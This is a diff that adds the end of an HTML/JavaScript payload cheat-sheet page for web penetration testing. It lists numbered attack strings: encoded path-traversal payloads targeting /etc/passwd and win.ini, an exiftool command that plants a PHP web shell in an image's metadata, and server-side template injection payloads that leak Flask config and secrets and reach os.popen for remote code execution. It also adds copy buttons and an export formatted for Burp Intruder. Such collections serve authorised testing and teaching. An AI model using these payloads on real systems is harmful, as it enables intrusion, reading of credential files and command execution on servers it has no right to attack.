@@ -689,4 +689,227 @@ const PAYLOADS = [
 {"id":472,"category":"Path Traversal","subcategory":"Nested // x6","payload":"....//....//....//....//....//....//etc/passwd","description":"Six-level nested-slash bypass."},
 {"id":473,"category":"Path Traversal","subcategory":"Nested // x7","payload":"....//....//....//....//....//....//....//etc/passwd","description":"Seven-level nested-slash bypass."},
 {"id":474,"category":"Path Traversal","subcategory":"Alternating ./ x3","payload":"..././..././..././etc/passwd","description":"Alternating dots/slashes to bypass naive filters."},
-{"id":475,"category":"Path Traversal","subcategory":"Alternating
+{"id":475,"category":"Path Traversal","subcategory":"Alternating ./ x4","payload":"..././..././..././..././etc/passwd","description":"Four-level alternating bypass."},
+{"id":476,"category":"Path Traversal","subcategory":"Alternating ./ x5","payload":"..././..././..././..././..././etc/passwd","description":"Five-level alternating bypass."},
+{"id":477,"category":"Path Traversal","subcategory":"Partial URL-encoded (4)","payload":"..%2f..%2f..%2f..%2fetc%2fpasswd","description":"Mixed literal dots with encoded slashes (4 levels)."},
+{"id":478,"category":"Path Traversal","subcategory":"Partial URL-encoded (5)","payload":"..%2f..%2f..%2f..%2f..%2fetc%2fpasswd","description":"Five-level partial encoding."},
+{"id":479,"category":"Path Traversal","subcategory":"Partial URL-encoded (6)","payload":"..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd","description":"Six-level partial encoding."},
+{"id":480,"category":"Path Traversal","subcategory":"Double URL-encoded (3)","payload":"%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd","description":"Double-encoded traversal (3 levels)."},
+{"id":481,"category":"Path Traversal","subcategory":"Double URL-encoded (4)","payload":"%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd","description":"Double-encoded traversal (4 levels)."},
+{"id":482,"category":"Path Traversal","subcategory":"Double URL-encoded (5)","payload":"%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd","description":"Double-encoded traversal (5 levels)."},
+{"id":483,"category":"Path Traversal","subcategory":"Overlong UTF-8 slash (3)","payload":"%2e%2e%c0%af%2e%2e%c0%af%2e%2e%c0%afetc%2fpasswd","description":"Overlong UTF-8 slash (0xC0 0xAF) — 3 levels."},
+{"id":484,"category":"Path Traversal","subcategory":"Overlong UTF-8 slash (4)","payload":"%2e%2e%c0%af%2e%2e%c0%af%2e%2e%c0%af%2e%2e%c0%afetc%2fpasswd","description":"Overlong UTF-8 slash — 4 levels."},
+{"id":485,"category":"Path Traversal","subcategory":"Overlong UTF-8 dot (3)","payload":"%2e%2e%c0%ae%2e%2e%c0%ae%2e%2e%c0%aeetc%2fpasswd","description":"Overlong UTF-8 dot encoding — 3 levels."},
+{"id":486,"category":"Path Traversal","subcategory":"Windows encoded backslash (3)","payload":"%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini","description":"URL-encoded backslash traversal for Windows."},
+{"id":487,"category":"Path Traversal","subcategory":"Windows encoded backslash (4)","payload":"%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini","description":"Four-level encoded backslash traversal."},
+{"id":488,"category":"Path Traversal","subcategory":"Windows encoded backslash (5)","payload":"%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini","description":"Five-level encoded backslash traversal."},
+{"id":489,"category":"Path Traversal","subcategory":"Windows partial backslash (3)","payload":"..%5c..%5c..%5cwindows%5cwin.ini","description":"Partially encoded backslash traversal (3)."},
+{"id":490,"category":"Path Traversal","subcategory":"Windows partial backslash (4)","payload":"..%5c..%5c..%5c..%5cwindows%5cwin.ini","description":"Partially encoded backslash traversal (4)."},
+{"id":491,"category":"Path Traversal","subcategory":"Windows encoded forward-slash (3)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fwindows%2fwin.ini","description":"URL-encoded forward-slash traversal to win.ini (3)."},
+{"id":492,"category":"Path Traversal","subcategory":"Windows encoded forward-slash (4)","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fwindows%2fwin.ini","description":"Four-level forward-slash traversal."},
+{"id":493,"category":"Path Traversal","subcategory":"Windows null-byte suffix","payload":"%2e%2e%5c%2e%2e%5c%2e%2e%5cwindows%5cwin.ini%00","description":"Windows win.ini with trailing null byte."},
+{"id":494,"category":"Path Traversal","subcategory":"Null byte suffix","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd%00","description":"Null byte terminates any appended extension."},
+{"id":495,"category":"Path Traversal","subcategory":"Double-encoded null byte","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd%2500","description":"Double-encoded null byte for a second decode pass."},
+{"id":496,"category":"Path Traversal","subcategory":"Query-string trick","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd%3f","description":"Trailing ? so the app ignores the suffix."},
+{"id":497,"category":"Path Traversal","subcategory":"Fragment trick","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd%23","description":"Trailing # so the app ignores the suffix."},
+{"id":498,"category":"Path Traversal","subcategory":"Query + fragment","payload":"%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd%3f%23","description":"Both ? and # as suffix cutters."},
+
+/* ============================================================
+   EXIFTOOL COMMANDS
+   ============================================================ */
+{"id":499,"category":"Exiftool Commands","subcategory":"Inject PHP comment","payload":"exiftool -Comment='<?php system($_GET[\"cmd\"]); ?>' image.jpg","description":"Write a PHP payload into the JPEG comment tag."},
+{"id":500,"category":"Exiftool Commands","subcategory":"Multi-tag payload","payload":"exiftool -Copyright='Payload' -Artist='Pentest' image.jpg","description":"Populate multiple metadata fields."},
+{"id":501,"category":"Exiftool Commands","subcategory":"Strip all metadata","payload":"exiftool -all= image.jpg","description":"Remove all metadata (cleanup / OPSEC)."},
+{"id":502,"category":"Exiftool Commands","subcategory":"Extract thumbnail","payload":"exiftool -b -ThumbnailImage image.jpg > thumbnail.jpg","description":"Dump an embedded thumbnail (can hide data)."},
+{"id":503,"category":"Exiftool Commands","subcategory":"Verbose dump","payload":"exiftool -v image.jpg","description":"Verbose metadata inspection."},
+
+/* ============================================================
+   SERVER-SIDE TEMPLATE INJECTION (SSTI)
+   ============================================================ */
+{"id":504,"category":"Server-Side Template Injection (SSTI)","subcategory":"Arithmetic probe","payload":"{{7*7}}","description":"Classic SSTI detection — result of 49 confirms template evaluation."},
+{"id":505,"category":"Server-Side Template Injection (SSTI)","subcategory":"String arithmetic probe","payload":"{{7*'7'}}","description":"Returns '7777777' on Jinja2/Twig, distinguishing engines."},
+{"id":506,"category":"Server-Side Template Injection (SSTI)","subcategory":"Config leak","payload":"{{config}}","description":"Dump Flask config object."},
+{"id":507,"category":"Server-Side Template Injection (SSTI)","subcategory":"Config items","payload":"{{config.items()}}","description":"Dump config items as iterable of (key, value)."},
+{"id":508,"category":"Server-Side Template Injection (SSTI)","subcategory":"Self object","payload":"{{self}}","description":"Reference the template's own scope object."},
+{"id":509,"category":"Server-Side Template Injection (SSTI)","subcategory":"Request object","payload":"{{request}}","description":"Reference the current Flask request object."},
+{"id":510,"category":"Server-Side Template Injection (SSTI)","subcategory":"Request application","payload":"{{request.application}}","description":"Reach the WSGI application via request."},
+{"id":511,"category":"Server-Side Template Injection (SSTI)","subcategory":"Request environ","payload":"{{request.environ}}","description":"Dump WSGI environ (secrets, headers, etc.)."},
+{"id":512,"category":"Server-Side Template Injection (SSTI)","subcategory":"App object","payload":"{{app}}","description":"Reference the Flask app object."},
+{"id":513,"category":"Server-Side Template Injection (SSTI)","subcategory":"Flask get_flashed_messages","payload":"{{get_flashed_messages}}","description":"Call Flask's flash message accessor (globals enumeration)."},
+{"id":514,"category":"Server-Side Template Injection (SSTI)","subcategory":"url_for","payload":"{{url_for}}","description":"Reference Flask url_for in the template globals."},
+{"id":515,"category":"Server-Side Template Injection (SSTI)","subcategory":"MRO subclasses (idx 2)","payload":"{{''.__class__.__mro__[2].__subclasses__()}}","description":"Enumerate subclasses of object — find useful classes for RCE."},
+{"id":516,"category":"Server-Side Template Injection (SSTI)","subcategory":"MRO subclasses (idx 1)","payload":"{{''.__class__.__mro__[1].__subclasses__()}}","description":"Same, MRO index 1 (base type)."},
+{"id":517,"category":"Server-Side Template Injection (SSTI)","subcategory":"MRO subclasses (idx 0)","payload":"{{''.__class__.__mro__[0].__subclasses__()}}","description":"Same, MRO index 0 (str)."},
+{"id":518,"category":"Server-Side Template Injection (SSTI)","subcategory":"Read /etc/passwd (idx 40)","payload":"{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}","description":"Classic file read via the file() subclass (Python 2)."},
+{"id":519,"category":"Server-Side Template Injection (SSTI)","subcategory":"Globals via linecache","payload":"{{''.__class__.__mro__[2].__subclasses__()[59].__init__.__globals__['linecache'].__dict__['os'].popen('id').read()}}","description":"Reach os.popen through linecache globals for RCE (truncated form in source)."}
+];
+
+const CATEGORIES = [
+  "Upload Insecure Files","PHP Web Shells","Web Shells (One-liners)","Polyglot Payloads",
+  "Command Injection","Cross-Site Scripting (XSS)","SQL Injection","File Inclusion (LFI/RFI)",
+  "Server-Side Request Forgery (SSRF)","XML External Entity (XXE)","Deserialization",
+  "Path Traversal","Exiftool Commands","Server-Side Template Injection (SSTI)"
+];
+
+// Per-category accent colors for the left bars / nav.
+const COLORS = {
+  "Upload Insecure Files":"#f778ba","PHP Web Shells":"#ff7b72","Web Shells (One-liners)":"#ffa657",
+  "Polyglot Payloads":"#d2a8ff","Command Injection":"#ff9492","Cross-Site Scripting (XSS)":"#7ee787",
+  "SQL Injection":"#79c0ff","File Inclusion (LFI/RFI)":"#56d4dd",
+  "Server-Side Request Forgery (SSRF)":"#f0883e","XML External Entity (XXE)":"#a5d6ff",
+  "Deserialization":"#e3b341","Path Traversal":"#6cb6ff","Exiftool Commands":"#8ddb8c",
+  "Server-Side Template Injection (SSTI)":"#ff7b9c"
+};
+function slug(s){return s.toLowerCase().replace(/[^a-z0-9]+/g,'-').replace(/^-|-$/g,'');}
+
+// --- lightweight, safe syntax highlighting -----------------------------
+function esc(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+function highlight(raw){
+  let s = esc(raw);
+  s = s.replace(/(&lt;\?php|\?&gt;|&lt;%=?|%&gt;)/g,'<span class="tok-tag">$1</span>');
+  s = s.replace(/(&lt;\/?[a-zA-Z][\w-]*&gt;?)/g, m => '<span class="tok-tag">'+m+'</span>');
+  s = s.replace(/(\$_?[A-Za-z_]\w*)/g,'<span class="tok-var">$1</span>');
+  s = s.replace(/\b(SELECT|UNION|FROM|WHERE|DROP|TABLE|OR|AND|NULL|CONVERT|SLEEP|SYSTEM|ENTITY|DOCTYPE)\b/g,
+        '<span class="tok-kw">$1</span>');
+  s = s.replace(/(&#39;[^&]*?&#39;|&quot;[^&]*?&quot;)/g,'<span class="tok-str">$1</span>');
+  return s;
+}
+
+// --- clipboard with fallback -------------------------------------------
+function copyText(text){
+  if(navigator.clipboard && window.isSecureContext){
+    return navigator.clipboard.writeText(text);
+  }
+  return new Promise((res,rej)=>{
+    const ta=document.createElement('textarea');
+    ta.value=text; ta.style.position='fixed'; ta.style.opacity='0';
+    document.body.appendChild(ta); ta.focus(); ta.select();
+    try{document.execCommand('copy');res();}catch(e){rej(e);}finally{document.body.removeChild(ta);}
+  });
+}
+let toastT;
+function toast(msg){
+  const t=document.getElementById('toast'); t.textContent=msg; t.classList.add('show');
+  clearTimeout(toastT); toastT=setTimeout(()=>t.classList.remove('show'),1400);
+}
+
+// --- render -------------------------------------------------------------
+const main=document.getElementById('main');
+const navList=document.getElementById('navList');
+
+function build(){
+  navList.innerHTML=''; main.innerHTML='';
+  CATEGORIES.forEach(cat=>{
+    const items=PAYLOADS.filter(p=>p.category===cat);
+    const color=COLORS[cat]||'var(--accent)';
+    // nav
+    const a=document.createElement('a');
+    a.dataset.cat=cat; a.style.borderLeftColor=color;
+    a.innerHTML='<span>'+esc(cat)+'</span><span class="n">'+items.length+'</span>';
+    a.onclick=()=>{document.getElementById('cat-'+slug(cat)).scrollIntoView();closeMenu();};
+    navList.appendChild(a);
+    // section
+    const sec=document.createElement('section');
+    sec.className='cat'; sec.id='cat-'+slug(cat); sec.dataset.cat=cat;
+    sec.style.setProperty('--c',color);
+    const h=document.createElement('div'); h.className='cat-head';
+    h.innerHTML='<span class="bar"></span><h2>'+esc(cat)+'</h2><span class="cnt">'+items.length+' payloads</span>';
+    sec.appendChild(h);
+    const grid=document.createElement('div'); grid.className='cards';
+    items.forEach(p=>grid.appendChild(cardEl(p,color)));
+    sec.appendChild(grid);
+    main.appendChild(sec);
+  });
+  document.getElementById('total').textContent=PAYLOADS.length;
+}
+
+function cardEl(p,color){
+  const c=document.createElement('div'); c.className='card'; c.style.setProperty('--c',color);
+  c.dataset.hay=(p.category+' '+p.subcategory+' '+p.payload+' '+p.description).toLowerCase();
+
+  const top=document.createElement('div'); top.className='card-top';
+  const sub=document.createElement('span'); sub.className='sub'; sub.textContent=p.subcategory; sub.title=p.subcategory;
+  const btn=document.createElement('button'); btn.className='copy'; btn.textContent='copy';
+  btn.onclick=()=>{copyText(p.payload).then(()=>{
+      btn.textContent='copied'; btn.classList.add('ok'); toast('Copied to clipboard');
+      setTimeout(()=>{btn.textContent='copy';btn.classList.remove('ok');},1100);
+    }).catch(()=>toast('Copy failed'));};
+  top.appendChild(sub); top.appendChild(btn);
+
+  const pre=document.createElement('pre'); pre.className='code'; pre.innerHTML=highlight(p.payload);
+  const d=document.createElement('div'); d.className='desc'; d.textContent=p.description;
+
+  c.appendChild(top); c.appendChild(pre); c.appendChild(d);
+  return c;
+}
+
+// --- search -------------------------------------------------------------
+const shownEl=document.getElementById('shown');
+function applyFilter(q){
+  q=q.trim().toLowerCase();
+  let shown=0;
+  document.querySelectorAll('section.cat').forEach(sec=>{
+    let visible=0;
+    sec.querySelectorAll('.card').forEach(card=>{
+      const match=!q||card.dataset.hay.includes(q);
+      card.style.display=match?'':'none';
+      if(match){visible++;shown++;}
+    });
+    sec.style.display=visible?'':'none';
+  });
+  shownEl.textContent=shown;
+  let empty=document.getElementById('empty');
+  if(!shown){
+    if(!empty){empty=document.createElement('div');empty.id='empty';empty.className='empty';main.appendChild(empty);}
+    empty.textContent='No payloads match "'+q+'"';
+  }else if(empty){empty.remove();}
+}
+
+// --- download for Intruder ---------------------------------------------
+// Exports ONLY the currently visible payloads (respects the search filter).
+// One payload per line — paste directly into Burp Intruder: Payloads > Simple list > Paste.
+document.getElementById('dlBtn').onclick=()=>{
+  const lines=[];
+  document.querySelectorAll('section.cat').forEach(sec=>{
+    if(sec.style.display==='none') return;
+    const cat=sec.dataset.cat;
+    const inCat=[];
+    sec.querySelectorAll('.card').forEach(card=>{
+      if(card.style.display==='none') return;
+      const pre=card.querySelector('pre.code');
+      if(pre) inCat.push(pre.textContent);
+    });
+    if(inCat.length){
+      lines.push('# '+cat);
+      inCat.forEach(p=>lines.push(p));
+      lines.push('');
+    }
+  });
+
+  if(!lines.length){ toast('Nothing to download'); return; }
+
+  const blob=new Blob([lines.join('\n')],{type:'text/plain;charset=utf-8'});
+  const url=URL.createObjectURL(blob);
+  const a=document.createElement('a');
+  a.href=url;
+  a.download='payloads-intruder.txt';
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
+  setTimeout(()=>URL.revokeObjectURL(url),1500);
+  toast('Downloaded '+ (lines.length) +' lines');
+};
+
+// --- mobile menu --------------------------------------------------------
+const sidebar=document.getElementById('sidebar'),scrim=document.getElementById('scrim');
+function closeMenu(){sidebar.classList.remove('open');scrim.classList.remove('show');}
+document.getElementById('menuBtn').onclick=()=>{sidebar.classList.toggle('open');scrim.classList.toggle('show');};
+scrim.onclick=closeMenu;
+
+document.getElementById('search').addEventListener('input',e=>applyFilter(e.target.value));
+
+build();
+applyFilter('');
+</script>
+</body>
+</html>
